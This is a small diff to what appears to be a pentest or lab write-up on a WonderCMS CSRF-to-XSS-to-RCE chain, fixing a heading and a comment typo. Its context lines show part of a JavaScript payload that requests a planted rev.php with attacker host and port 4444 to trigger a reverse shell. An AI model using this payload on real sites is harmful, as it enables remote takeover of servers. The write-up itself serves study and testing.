@@ -140,7 +140,7 @@ We filter responses based on their size to identify which ones are relevant but 
 
 <figure><img src="../../../.gitbook/assets/image (1396).png" alt=""><figcaption></figcaption></figure>
 
-## Vulnerability Wonder ([CSRF](../../../web-vulnerabilities/owasp-top-10-vulnerabilities/vulnerability-cross-site-request-forgery-csrf)): (XSS to RCE) <a href="#vulnerabilite-chamilo-gestionnaire-de-contenu" id="vulnerabilite-chamilo-gestionnaire-de-contenu"></a>
+## WonderCMS Vulnerability ([CSRF](../../../web-vulnerabilities/owasp-top-10-vulnerabilities/vulnerability-cross-site-request-forgery-csrf)): (XSS to RCE) <a href="#wondercms-vulnerability" id="wondercms-vulnerability"></a>
 
 **Directory search:**/
 We use Gobuster to search directories on the site:
@@ -210,7 +210,7 @@ xhr3.onload = function() {
        var port = "4444";
        var xhr5 = new XMLHttpRequest();
        xhr5.withCredentials = true;
-       // trigger reverse shell script and provide listner ip & port
+       // trigger reverse shell script and provide listener ip & port
        xhr5.open("GET", whateverURL+"/themes/whatever/rev.php?lhost=" + ip + "&lport=" + port);
        xhr5.send();
      }
